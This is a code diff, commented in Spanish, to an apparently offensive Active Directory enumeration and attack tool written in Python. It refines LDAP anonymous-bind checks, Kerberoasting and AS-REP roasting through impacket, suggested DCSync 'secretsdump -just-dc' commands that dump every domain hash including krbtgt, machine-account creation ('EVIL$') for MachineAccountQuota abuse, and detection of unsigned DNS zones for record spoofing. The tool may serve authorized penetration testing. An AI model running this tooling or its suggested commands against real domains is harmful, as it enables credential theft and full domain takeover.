@@ -8612,7 +8612,14 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
                     "LDAP: bind anónimo aceptado pero sin lectura (el DC deniega la enum anónima) → "
                     "--groups/--pass-pol/get-desc-users necesitan credenciales (saltados: devolverían lo mismo)"))
         else:
-            res["findings"].append(("info", "LDAP sin bind anónimo (null/guest no entran) → la enum LDAP necesita credenciales"))
+            # LDAP-8: nxc (vía impacket, protocols/ldap.py: auth_choice='sasl' salvo
+            # --simple-bind) intenta GSS-SPNEGO/NTLM incluso con usuario vacío — este fallo es
+            # «nxc no abrió sesión NTLM», NO «no hay bind anónimo LDAP a secas» (un OpenLDAP con
+            # bind simple anónimo, o un AD con NTLM restringido, caen aquí igual). El bind
+            # simple real se prueba justo abajo con ldapsearch -x.
+            res["findings"].append(("info",
+                "LDAP: nxc no abrió sesión nula por NTLM/SASL → la enum LDAP con nxc necesita "
+                "credenciales (el bind SIMPLE anónimo se prueba aparte con ldapsearch, ver abajo)"))
         # Roasting con impacket (GetNPUsers/GetUserSPNs), NO con los flags de nxc: pedido
         # explícito del operador (la herramienta de referencia de cada ataque). Placeholders
         # DOMINIO/USER:PASS → se rellenan solos si luego se confirma dominio+credencial (ver
@@ -8635,6 +8642,28 @@ def fp_ldap(ip, ports, services, host, deep, base=None):
         if ncs:
             res["findings"].append(("info", f"LDAP base DN: {', '.join(n.strip() for n in ncs[:4])}"))
             res["next"].append(f"ldapsearch -x -H ldap://{ip} -b {shlex.quote(ncs[0].strip())}   # volcado anónimo del árbol")
+            # LDAP-8: el fallo de nxc arriba es «no hay sesión NTLM/SASL», no «sin bind anónimo»
+            # — un OpenLDAP (o un AD con NTLM restringido) puede seguir aceptando un bind SIMPLE
+            # anónimo que SÍ lee el árbol. Lectura pequeña (-z 50, igual que un 'namingContexts'
+            # no lo demuestra por sí solo) para decidir de verdad: legible, denegado o no
+            # comprobado — en vez de dejar que "LDAP sin bind anónimo" (arriba) se lea como la
+            # última palabra sobre el árbol entero.
+            base_dn0 = ncs[0].strip()
+            rc, anon_out = _run_capture_retry(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-b", base_dn0,
+                 "-s", "sub", "-z", "50", "(objectClass=*)", "dn"], timeout=20, quiet=True)
+            _anon_err = _ldapsearch_bind_error(anon_out) or _ldapsearch_query_error(rc, anon_out)
+            _anon_n = len(re.findall(r"(?mi)^dn:", anon_out or ""))
+            _step(res, f"ldapsearch -x -H ldap://{ip} -b {shlex.quote(base_dn0)} -s sub -z 50 '(objectClass=*)' dn",
+                  _anon_n > 0, anon_out, note="¿el árbol LDAP se lee con bind SIMPLE anónimo (sin credenciales)?")
+            if _anon_n > 0:
+                res["findings"].append(("alta",
+                    f"LDAP: árbol legible con bind SIMPLE anónimo (sin credenciales) — {_anon_n} entrada(s) "
+                    "de muestra (ver 'volcado anónimo del árbol' arriba para el resto)"))
+            elif _anon_err:
+                res["findings"].append(("info", f"LDAP: bind simple anónimo NO comprobado — «{_anon_err}»"))
+            else:
+                res["findings"].append(("info", "LDAP: bind simple anónimo aceptado pero el árbol no devolvió entradas (lectura anónima denegada)"))
             # Trusts de dominio/bosque: objeto trustedDomain, de SOLO LECTURA y SIN credenciales
             # — casi siempre denegado en un AD mínimamente endurecido, pero gratis intentarlo
             # (mismo base DN ya resuelto arriba, ninguna consulta de red adicional de peso). nxc
@@ -20496,10 +20525,26 @@ _GMSA_UNREADABLE_RE = re.compile(
 
 def _parse_gmsa_unreadable(out):
     """[(cuenta, [principals que SÍ pueden leerla])] de las gMSA no legibles con esta credencial
-    en la salida de `nxc ldap --gmsa`. Puro → testeable sin red."""
+    en la salida de `nxc ldap --gmsa`. Puro → testeable sin red.
+
+    LDAP-9: nxc imprime `principal_with_read` con un f-string directo sobre la variable Python
+    (gmsa(), protocols/ldap.py) — con UN principal es el nombre SUELTO ('Domain Computers',
+    puede llevar espacios); con varios es el repr de una lista ("['Web Admins', 'jdoe']"). El
+    regex viejo (`[A-Za-z0-9._$-]+`) partía CUALQUIER nombre con espacio en varios trozos
+    ('Domain Computers' → ['Domain', 'Computers']) — principals que no existen, y encima se
+    perdía 'Domain Computers' (el valor más interesante con MachineAccountQuota>0)."""
     rows = []
     for acct, princ in _GMSA_UNREADABLE_RE.findall(out or ""):
-        names = [x for x in re.findall(r"[A-Za-z0-9._$-]+", princ.strip()) if x]
+        princ = princ.strip()
+        if princ.startswith("["):
+            try:
+                names = [str(x) for x in ast.literal_eval(princ)]
+            except (ValueError, SyntaxError):
+                names = []
+        elif princ:
+            names = [princ]
+        else:
+            names = []
         rows.append((acct, names))
     return rows
 
@@ -20518,6 +20563,27 @@ def _impacket_hashes(secret):
     return secret if (secret and ":" in secret) else f"{_LM_HASH_EMPTY}:{secret}"
 
 
+_NT_HASH_EMPTY = "31d6cfe0d16ae931b73c59d7e0c089c0"   # hash NT de la contraseña vacía (RFC 4757/MS-NLMP)
+
+
+def _impacket_hashes_args(secret, is_hash):
+    """['-hashes', 'LM:NT'] para GetUserSPNs/GetNPUsers/secretsdump, o [] si no hace falta.
+
+    LDAP-13: con `secret == ''` (contraseña vacía aportada, p. ej. PASSWD_NOTREQD) y SIN hash,
+    impacket construye 'DOMINIO/user:@host' — parse_target ve password='' y, sin -hashes/
+    -no-pass, llama a getpass() ANTES de conectar (examples/utils.py 0.13.1): el 'Password:'
+    sale en la terminal del operador y el run se queda parado hasta el timeout, sin probar
+    de verdad la contraseña vacía. '-no-pass' tampoco sirve: en GetNPUsers cambia el MODO de
+    trabajo (pide el TGT sin preauth en vez de autenticar). El hash NT de la cadena vacía SÍ
+    prueba la contraseña vacía de verdad (NTLM con password vacío == NTLM con ese hash).
+    Puro → testeable sin red."""
+    if is_hash:
+        return ["-hashes", _impacket_hashes(secret)]
+    if secret == "":
+        return ["-hashes", _impacket_hashes(_NT_HASH_EMPTY)]
+    return []
+
+
 def _secretsdump_hash(out, user):
     """Hash NT de UNA cuenta concreta en la salida de secretsdump.py: formato estándar
     'usuario:RID:lm:nt:::' (el mismo que _parse_nxc_sam). None si la cuenta no aparece —
@@ -20530,7 +20596,13 @@ def _secretsdump_hash(out, user):
 def _parse_adidnsdump_csv(text):
     """Filas 'tipo,nombre,valor' del records.csv de adidnsdump (formato confirmado en su
     código fuente, dnsdump.py: cabecera 'type,name,value', sin comillas/escapado) — descarta
-    la cabecera y los registros sin resolver ('?,?'). Devuelve [(tipo, nombre, valor)].
+    la cabecera y las filas SIN NOMBRE (no identifican nada: dnsdump.py las escribe como
+    '?,?,?' cuando ni siquiera pudo resolver la rama del DN). Devuelve [(tipo, nombre, valor)].
+
+    LDAP-10: una fila '?,nombre,?' SÍ trae un nombre real (dnsdump.py: recordname sale del DN
+    aunque el valor no se resuelva, p. ej. sin '-r' o un registro que esta credencial no puede
+    leer) — se conservaba y se descartaba entera, perdiendo nombres de equipos/servicios internos
+    que SÍ están en el CSV. Esas filas se devuelven con tipo 'oculto' en vez de perderse.
     Puro → testable sin red."""
     rows = []
     for line in (text or "").splitlines():
@@ -20538,9 +20610,12 @@ def _parse_adidnsdump_csv(text):
         if not line or line == "type,name,value":
             continue
         parts = line.split(",", 2)
-        if len(parts) != 3 or parts[0] == "?" or parts[1] == "?":
+        if len(parts) != 3 or parts[1] == "?":
             continue
-        rows.append(tuple(parts))
+        if parts[0] == "?":
+            rows.append(("oculto", parts[1], parts[2]))
+        else:
+            rows.append(tuple(parts))
     return rows
 
 
@@ -20819,6 +20894,7 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # ejecutar un flag muerto. La delegación (sin restricciones Y restringida) ya la detectan
     # las queries ldapsearch dedicadas del bloque de credencial en claro (unconstrained 524288
     # + msDS-AllowedToDelegateTo), que dan el hallazgo real sin depender de ese flag.
+    _ldap_pwn3d = False   # LDAP-15/RARO-14: ver dentro del bucle
     for mod, note in (("--users", "usuarios del dominio por LDAP (con credencial: lista completa)"),
                       ("--groups", "grupos del dominio (Domain Admins, delegaciones)"),
                       ("--pass-pol", "política de contraseñas del dominio"),
@@ -20835,12 +20911,37 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # nxc sale con 0 aunque el login falle → exige además un '[+]' real (auditoría E5).
         _step(res, f"{nxc} ldap {ip} {shown_auth} {mod}", rc == 0 and _nxc_login_ok(out), mask(out), note=note)
         _surface_ad_enum(res, u, mod, out, base, seen, is_dc=is_dc, ip=ip, rc=rc)
+        # LDAP-15/RARO-14: nxc calcula '(Pwn3d!)' en el login de ESTE mismo comando por SID/RID
+        # (512/519/544/S-1-5-32-549/551, con anidamiento vía 1.2.840.113556.1.4.1941 — código
+        # fuente real de nxc, check_if_admin()), no por nombre de grupo: vale aunque el DC esté
+        # en otro idioma o el camino sea un grupo anidado que el bucle de --groups de abajo (por
+        # nombre fijo en inglés) no vería. Se aprovecha esta salida YA capturada — ningún comando
+        # nuevo.
+        if "(Pwn3d!)" in (out or ""):
+            _ldap_pwn3d = True
+    if _ldap_pwn3d:
+        _add_once(res, "critica",
+            f"AD (cred {u}): «{u}» tiene privilegios de administrador de dominio por LDAP "
+            "(Pwn3d! — RID 512/519/544 o S-1-5-32-549/551, con grupos anidados; válido aunque "
+            "el DC esté en otro idioma) — mira el bucle de grupos de abajo para saber CUÁL, o "
+            "compruébalo con 'whoami /groups'",
+            "ldap-pwn3d", seen)
     # Membresía de los grupos que dan el dominio: '--groups "Domain Admins"' imprime SUS
     # MIEMBROS (el '--groups' de arriba, sin argumento, solo lista grupos con su recuento).
     # Saber QUIÉN es Domain/Enterprise Admin con una credencial ya validada enfoca el resto
     # del ataque (a quién suplantar/kerberoastear). Solo lectura. Enterprise Admins solo
     # existe en el dominio raíz del bosque: en un dominio hijo nxc dice 'not found' y
     # _parse_nxc_group_members lo descarta (sin ruido).
+    # LDAP-11: un timeout o login fallido en LAPS/gMSA/MAQ/grupos privilegiados/PSO/obsolete NO
+    # dejaba ningún aviso — se leía igual que "esta credencial no ve nada" (falso limpio). Se
+    # acumulan aquí los que fallan de verdad (sin '[+]' real o timeout) y se avisa UNA vez al
+    # final con _ld_mark, en vez de un hallazgo por cada módulo (ruido).
+    _ld_notchecked = []
+
+    def _ld_mark(label, rc_, out_):
+        if rc_ is None or not _nxc_login_ok(out_ or ""):
+            _ld_notchecked.append((label, _tool_error_line(out_) or ("timeout" if rc_ is None else "sin '[+]' de login")))
+
     if is_dc:
         # Grupos privilegiados con una vía de privesc CONOCIDA cuando la credencial
         # APORTADA está entre sus miembros (operator-asked: "toda detección posible que
@@ -20862,6 +20963,10 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             _step(res, f'{nxc} ldap {ip} {shown_auth} --groups {shlex.quote(grp)}', bool(members), mask(out),
                   note=f"miembros del grupo '{grp}' (quién controla el dominio) — solo lectura")
             if not members:
+                # "Group not found" (p. ej. Enterprise Admins en un dominio hijo) es normal y
+                # sigue en silencio (login sí entró, _nxc_login_ok lo distingue de un timeout
+                # o un login realmente fallido — ver _ld_mark).
+                _ld_mark(f"grupo '{grp}'", rc, out)
                 continue
             _add_once(res, "alta",
                       f"AD (cred {u}): '{grp}' — {len(members)} miembro(s): "
@@ -20888,9 +20993,16 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 _da_txt = (f"AD (cred {u}): DCSync viable — «{u}» es miembro de '{grp}' → volcar TODOS "
                            "los hashes del dominio (krbtgt incluido) sin depender de una ACE directa")
                 if _add_once(res, "critica", _da_txt, "DCSync viable", seen):
+                    # LDAP-4/KRB-5: con Kerberos, secretsdump pide el SPN 'cifs/<lo que va tras
+                    # la @>' — con la IP ahí el KDC responde KDC_ERR_S_PRINCIPAL_UNKNOWN (mismo
+                    # arreglo ya aplicado más abajo en el DCSync-rights check: @FQDN + -dc-ip/
+                    # -target-ip IP). Sin dc_host no hay forma de arreglarlo del todo: se deja
+                    # @ip (como antes) en vez de un FQDN inventado.
                     _da_krb = "-k " if use_krb else ""
-                    _da_auth = (f"-hashes :{_sec_url} {_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}@{ip}" if is_hash
-                                else f"{_da_krb}{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{ip}")
+                    _da_host = dc_host if (use_krb and dc_host) else ip
+                    _da_dcip = f"-dc-ip {ip} -target-ip {ip} " if (use_krb and dc_host) else ""
+                    _da_auth = (f"-hashes :{_sec_url} {_da_krb}{_da_dcip}{domain or 'DOMINIO'}/{shlex.quote(u)}@{_da_host}" if is_hash
+                                else f"{_da_krb}{_da_dcip}{domain or 'DOMINIO'}/{shlex.quote(u)}:{_sec_url}@{_da_host}")
                     _attach_cmd(res, _da_txt, [
                         f"impacket-secretsdump -just-dc {_da_auth}   # DCSync por membresía de '{grp}' "
                         "confirmada arriba: vuelca el NTDS entero (añade '-just-dc-user krbtgt' para solo "
@@ -20983,14 +21095,25 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         maq_f = _maq_finding(_parse_maq(out), prefix=f"AD (cred {u})")
         _step(res, f"{nxc} ldap {ip} {shown_auth} -M maq", maq_f is not None, mask(out),
               note="MachineAccountQuota: ¿cuántas cuentas de equipo puede unir al dominio una cuenta cualquiera? (precondición de noPac/RBCD/Shadow Credentials)")
+        if maq_f is None:
+            _ld_mark("MachineAccountQuota", rc, out)
         if maq_f:
             _add_once(res, maq_f[0], maq_f[1], "MachineAccountQuota", seen)
             if maq_f[0] == "alta":
-                # -hashes *** (NO solo el ':' vacío del ident) cuando is_hash: sin esto, el
-                # comando sugerido autenticaría con contraseña VACÍA en vez de con el hash —
-                # mismo patrón que shown_hs/k_auth más abajo para GetUserSPNs/secretsdump.
+                # -hashes CON EL HASH REAL (NO solo el ':' vacío del ident) cuando is_hash: sin
+                # esto, el comando sugerido autenticaría con contraseña VACÍA en vez de con el
+                # hash — mismo patrón que shown_hs/k_auth más abajo para GetUserSPNs/secretsdump.
+                # LDAP-7: literal '***' sin mirar --hide-secrets (impacket no acepta '***' como
+                # hash: revienta en options.hashes.split(':')) — _sec_disp(secret, True) muestra
+                # el hash real por defecto y lo enmascara solo con --hide-secrets, como el resto.
                 ident = f"{domain or 'DOMINIO'}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}"
-                hs = ("-hashes *** " if is_hash else "") + ("-k " if use_krb else "")
+                # LDAP-6/KRB-6: addcomputer.py EXIGE '-dc-host' con '-k' (impacket 0.13.1,
+                # examples/addcomputer.py: "Kerberos auth requires DNS name of the target DC.
+                # Use -dc-host.") y sin él aborta antes de conectar; rbcd.py pasa por
+                # init_ldap_session/_get_machine_name, que sin dc_host hace un login SMB nulo
+                # — con NTLM desactivado (el caso que hace falta Kerberos) eso falla también.
+                hs = ((f"-hashes {_sec_disp(secret, True)} " if is_hash else "")
+                      + (f"-k -dc-host {dc_host} " if (use_krb and dc_host) else ("-k " if use_krb else "")))
                 res["next"].append(
                     f"{_impacket_suggest_bin('addcomputer')} -computer-name 'EVIL$' -computer-pass 'Passw0rd123!' "
                     f"-dc-ip {ip} {hs}{ident}   # MachineAccountQuota>0 confirmado arriba: crea una "
@@ -21221,9 +21344,17 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                     "'msDS-RevealOnDemandGroup msDS-NeverRevealGroup msDS-RevealedUsers'"
                     f"   # PRP del RODC {_roname}: quién SÍ se puede cachear, quién NUNCA y quién YA "
                     "está cacheado (su hash NT sería extraíble volcando el RODC)")
-                # Si YA hay cuentas cacheadas → crítico: sus hashes son extraíbles del RODC ahora.
-                if ro["revealed"]:
-                    _revn = list(dict.fromkeys(_rdn_cn(x) for x in ro["revealed"]))
+                # LDAP-18: msDS-RevealedUsers SIEMPRE incluye la propia cuenta de equipo del RODC
+                # y su krbtgt_NNNNN (ambos replican su secreto a SU PROPIO RODC por diseño, no son
+                # un fallo de la PRP) — sin filtrarlos, CUALQUIER RODC sano salía como "crítico"
+                # con credenciales cacheadas. Se comparan sin el '$' porque el sAMAccountName del
+                # RODC lo lleva y el CN (lo que da _rdn_cn) no.
+                _roname_bare = _roname.rstrip("$").lower()
+                _revn = [n for n in dict.fromkeys(_rdn_cn(x) for x in ro["revealed"])
+                         if n.rstrip("$").lower() != _roname_bare and not re.fullmatch(r"krbtgt_\d+", n, re.I)]
+                # Si YA hay cuentas (de USUARIO, filtradas arriba) cacheadas → crítico: sus hashes
+                # son extraíbles del RODC ahora.
+                if _revn:
                     _rev_f = (f"AD (cred {u}): el RODC {_roname} YA tiene credenciales CACHEADAS "
                               "(msDS-RevealedUsers): " + ", ".join(_revn[:10])
                               + (" …" if len(_revn) > 10 else "")
@@ -21250,6 +21381,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                             "objetivos reales de spray/relay"
                             + (" — añadidas a ad_users.txt" if _revtok else "")
                             + "; si alguna es privilegiada (Domain Admins, etc.) es ruta DIRECTA a DA")
+                elif ro["revealed"]:
+                    # Solo el propio equipo/krbtgt_NNNNN del RODC (normal, filtrado arriba) —
+                    # un RODC sano SIEMPRE tiene esto; no es un hallazgo.
+                    res["findings"].append(("info",
+                        f"AD (cred {u}): el RODC {_roname} no tiene cuentas de USUARIO cacheadas "
+                        "(solo su propia cuenta de equipo/krbtgt, normal en cualquier RODC)"))
                 # managedBy: quién administra el objeto equipo del RODC (vía de control de la PRP).
                 if ro["managedby"]:
                     res["next"].append(
@@ -21543,6 +21680,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                       "(msDS-PSOApplied; el contenedor de PSO no era legible) — revisa 'Applied Policy' en la "
                       "salida cruda del paso '--pso': puede ser más laxa que la política del dominio",
                       "PSO", seen)
+        else:
+            _ld_mark("PSO/FGPP", rc, psoout)
         # Hosts con un SO obsoleto (XP/Vista/7/8/8.1/Server 2003/2008/2012, sin parches desde
         # hace años) — objetivo de movimiento lateral directo si alguno sigue vivo en la red.
         # Formato de salida confirmado en el código fuente real de nxc (nxc/modules/
@@ -21563,6 +21702,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                       + ", ".join(f"{h} ({os_})" for h, _ip, os_ in obs_hosts[:10])
                       + (" …" if len(obs_hosts) > 10 else ""),
                       "SO obsoleto", seen)
+        else:
+            _ld_mark("equipos con SO obsoleto", rc, obsout)
         # Auditoría de ACLs abusables (mini-BloodHound de una pregunta): ¿esta credencial
         # tiene una ruta DIRECTA a Domain Admin por una ACL mal puesta (GenericAll sobre
         # Domain Admins, DCSync sobre el dominio…) sin montar BloodHound/Neo4j? Necesita el
@@ -21597,14 +21738,50 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # aborta el comando ENTERO ('Module GPP_PRIVILEGES is not supported for protocol ldap') antes
     # de conectar; se lanza por SMB en _creds_enum_smb, junto a gpp_password/gpp_autologin.
     if is_dc:
+        # NXC-17: dns-nonsecure (zonas DNS con dynamic update NO seguro → spoofing de registros,
+        # ver adidnsdump más abajo) y entra-id (servidor de sync con Entra ID — objetivo de alto
+        # valor) van en ESTE mismo lote: consultas LDAP pequeñas y de un solo objeto, igual de
+        # baratas que subnets/get-info-users. badsuccessor y sccm NO entran aquí: recorren MUCHOS
+        # objetos del árbol — un timeout o excepción de cualquiera de los dos se llevaría por
+        # delante el resto del lote (dump-computers incluido). adcs no entra: certipy ya cubre
+        # lo mismo y mejor cuando está disponible (ver bloque de certipy).
         _ldap_mods = ("dump-computers", "get-info-users", "get-userPassword",
-                      "get-unixUserPassword", "subnets")
+                      "get-unixUserPassword", "subnets", "dns-nonsecure", "entra-id")
         rc, _lout, _ = _run_nxc_mods(res, [nxc, "ldap", ip] + A(), _ldap_mods, 180, runner=_run_capture_retry)
         _lshown = f"{nxc} ldap {ip} {shown_auth} " + " ".join(f"-M {m}" for m in _ldap_mods)
         _lper = _nxc_split_by_module(_lout or "", _ldap_mods)
         _lhit = False
         _step(res, _lshown, False, mask(_lout),
-              note=f"LDAP (cred {u}) batched: computers/info/userPassword/unixUserPassword/subnets — SOLO LECTURA")
+              note=f"LDAP (cred {u}) batched: computers/info/userPassword/unixUserPassword/subnets/dns-nonsecure/entra-id — SOLO LECTURA")
+        # dns-nonsecure: zona(s) DNS con 'dynamic update' SIN firmar — cualquiera en la red puede
+        # crear/pisar un registro (spoofing) sin credenciales. Formato confirmado en el código
+        # fuente real (nxc/modules/dns-nonsecure.py): '[+] Domain/Forest DNS zone(s) allowing
+        # nonsecure dynamic updates' (banner, sin marcador real porque no hace falta highlight
+        # aparte si no hay zonas) + un highlight (SIN '[+]') por zona con el nombre, o '[-] No
+        # ... zones ...' si ninguna.
+        _dns_ns_zones = _nxc_payload_lines(_lper.get("dns-nonsecure", "") or "")
+        if _dns_ns_zones:
+            _lhit = True
+            _dns_f = (f"LDAP (cred {u}): {len(_dns_ns_zones)} zona(s) DNS con dynamic update SIN firmar: "
+                      + ", ".join(_dns_ns_zones[:8]) + (" …" if len(_dns_ns_zones) > 8 else "")
+                      + " — cualquiera en la red puede crear/pisar un registro sin credenciales")
+            if _add_once(res, "alta", _dns_f, "dns-nonsecure", seen):
+                _attach_cmd(res, _dns_f, [
+                    f"{nxc} ldap {ip} {shown_auth} -M dns-nonsecure   # confirma qué zona(s); "
+                    "con eso, un registro A falso se añade sin autenticar (nsupdate/dnstool.py)"])
+        # entra-id: servidor de sincronización con Entra ID (Azure AD Connect) — objetivo de alto
+        # valor (su cuenta MSOL_/ADSyncMSA suele tener DCSync). Formato confirmado en el código
+        # fuente real (nxc/modules/entra-id.py): '[+] Found Entra ID sync servers:' + un highlight
+        # 'host: ip (MSOL Account: cuenta)' por servidor; sin salida si no hay ninguno (normal:
+        # la mayoría de labs no tienen sync con Entra ID — no es un fallo, no se avisa).
+        _entra_payloads = _nxc_payload_lines(_lper.get("entra-id", "") or "")
+        _entra_hosts = [m.group(1) for m in (re.match(r"^(\S+):\s+\S+", p) for p in _entra_payloads) if m]
+        if _entra_hosts:
+            _lhit = True
+            _entra_f = (f"LDAP (cred {u}): servidor de sincronización con Entra ID (Azure AD Connect): "
+                        + ", ".join(_entra_payloads[:5])
+                        + " — su cuenta de servicio (MSOL_.../ADSyncMSA...) suele tener DCSync; objetivo de alto valor")
+            _add_once(res, "alta", _entra_f, "entra-id", seen)
         # dump-computers
         comps = _parse_dump_computers(_lper["dump-computers"])
         if comps:
@@ -21681,6 +21858,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             for _lcomp, _luser, _lpw in laps_hits:
                 if _lcomp.rstrip("$").lower() == _this_netbios:
                     _pool_add(pool, _luser, _lpw, False)
+    else:
+        _ld_mark("LAPS", rc, out)
     # gMSA (Group Managed Service Account): si esta credencial está en el grupo autorizado a
     # leer el managed password (msDS-ManagedPassword) de alguna gMSA, nxc --gmsa devuelve su
     # hash NT DIRECTAMENTE — no hay nada que crackear (la contraseña la gestiona el KDS, 120-240
@@ -21695,6 +21874,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     _step(res, f"{nxc} ldap {ip} {shown_auth} --gmsa", bool(gmsa_hits or gmsa_noread), mask(out),
           note="gMSA: ¿esta credencial puede leer el managed password (hash NT) de alguna gMSA? "
                "Debería poder muy poca gente — SOLO LECTURA (atributo LDAP); el hash se usa con pass-the-hash")
+    if not (gmsa_hits or gmsa_noread):
+        _ld_mark("gMSA", rc, out)
     for _gacct, _gprinc in gmsa_noread:
         _add_once(res, "info",
                   f"LDAP (cred {u}): gMSA «{_gacct}» existe pero esta credencial NO puede leer su managed "
@@ -21714,6 +21895,16 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # falla ahí (no suelen tener WinRM), así que el paso honesto es pass-the-hash con nxc
         # smb para ver DÓNDE es admin. Si manda '-d DOMINIO' (es cuenta de dominio, no local).
         _attach_cmd(res, _gmsa_f, [_loot_reuse_cmd(_gacct, _gnt, ip, is_hash=True, note="hash NT de gMSA")])
+    # LDAP-11: un solo hallazgo info con TODO lo que falló de verdad (timeout o login sin '[+]')
+    # en LAPS/gMSA/MAQ/grupos privilegiados/PSO/obsolete — antes esos módulos no dejaban ningún
+    # rastro y se leían igual que "esta credencial no ve nada" (falso limpio). Uno solo, no uno
+    # por módulo, para no llenar el informe de avisos.
+    if _ld_notchecked:
+        _ldnc_txt = ("; ".join(f"{lbl} («{err}»)" for lbl, err in _ld_notchecked[:6])
+                     + (" …" if len(_ld_notchecked) > 6 else ""))
+        res["findings"].append(("info",
+            f"LDAP (cred {u}): NO se pudieron comprobar de verdad (timeout o login sin respuesta "
+            f"válida, no 'sin datos'): {_ldnc_txt}. NO significa que estén limpios: repite a mano"))
     # Roasting: hashes crackeables offline → el mayor premio de tener UNA credencial de
     # dominio. Se vuelca a fichero en la carpeta del objetivo, listo para hashcat.
     # Kerberoast: con impacket-GetUserSPNs en vez de nxc --kerberoasting (mismo pedido
@@ -21740,7 +21931,10 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # GetUserSPNs no llega ni a autenticar y n=0 se reporta como "sin SPNs" en silencio.
         # dc_host (FQDN del DC, ya resuelto por el llamante — ver _creds_enum/certipy arriba)
         # evita esa resolución. Mismo patrón que certipy ('-target dc_host', más abajo).
-        k_auth = ((["-hashes", _impacket_hashes(secret)] if is_hash else [])
+        # LDAP-13: contraseña vacía aportada (p. ej. PASSWD_NOTREQD) y sin hash — sin esto,
+        # 'domain/user:@dc' con password='' hace que GetUserSPNs llame a getpass() (ver
+        # _impacket_hashes_args) y se quede esperando el teclado del operador.
+        k_auth = (_impacket_hashes_args(secret, is_hash)
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _k_cmd = [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile]
@@ -21759,8 +21953,12 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         # Si el binario no está instalado, rc TAMBIÉN sale None (FileNotFoundError) — no es un
         # timeout, así que no se anota como tal (ver _getuserspns_have arriba).
         _kpart = " (POSIBLEMENTE INCOMPLETO — GetUserSPNs superó el timeout de 90s; relánzalo a mano)" if (rc is None and _getuserspns_have) else ""
+        # LDAP-7: mismo arreglo que addcomputer/rbcd/dacledit arriba — mostrar el hash real
+        # (o '***' solo con --hide-secrets), nunca un '***' literal que no es lo ejecutado.
+        # LDAP-13: con contraseña vacía se muestra el '-hashes' que de verdad se ejecutó (arriba).
+        _k_empty_pw = not is_hash and secret == ""
         k_shown = (f"{getuserspns} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
-                   + ("-hashes *** " if is_hash else "")
+                   + (f"-hashes {_sec_disp(_NT_HASH_EMPTY if _k_empty_pw else secret, True)} " if (is_hash or _k_empty_pw) else "")
                    + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {kerb_outfile}")
         _step(res, k_shown, n > 0 and rc is not None, mask(_strip_ccache_noise(out)),
@@ -21804,7 +22002,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     if domain:
         # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba:
         # '-k' sin '-dc-host' falla contra un DC con NTLM desactivado (ver comentario arriba).
-        g_auth = ((["-hashes", _impacket_hashes(secret)] if is_hash else [])
+        # LDAP-13: mismo arreglo de contraseña vacía que GetUserSPNs arriba (getpass() bloqueante).
+        g_auth = (_impacket_hashes_args(secret, is_hash)
                   + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
         _g_cmd = [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile]
@@ -21817,8 +22016,9 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
         if not _getnpusers_have:
             res["missing"].append(f"{getnpusers} (impacket-scripts / pip install impacket)")
         _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if (rc is None and _getnpusers_have) else ""
+        _g_empty_pw = not is_hash and secret == ""
         g_shown = (f"{getnpusers} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
-                   + ("-hashes *** " if is_hash else "")
+                   + (f"-hashes {_sec_disp(_NT_HASH_EMPTY if _g_empty_pw else secret, True)} " if (is_hash or _g_empty_pw) else "")
                    + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {asrep_outfile}")
         _step(res, g_shown, n > 0 and rc is not None, mask(_strip_ccache_noise(out)),
@@ -21836,7 +22036,18 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                 "sincroniza el reloj y repite, no lo des por limpio."))
             res["next"].append(f"sudo ntpdate {ip} && {g_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
         elif _getnpusers_have and "No entries found" not in (out or ""):
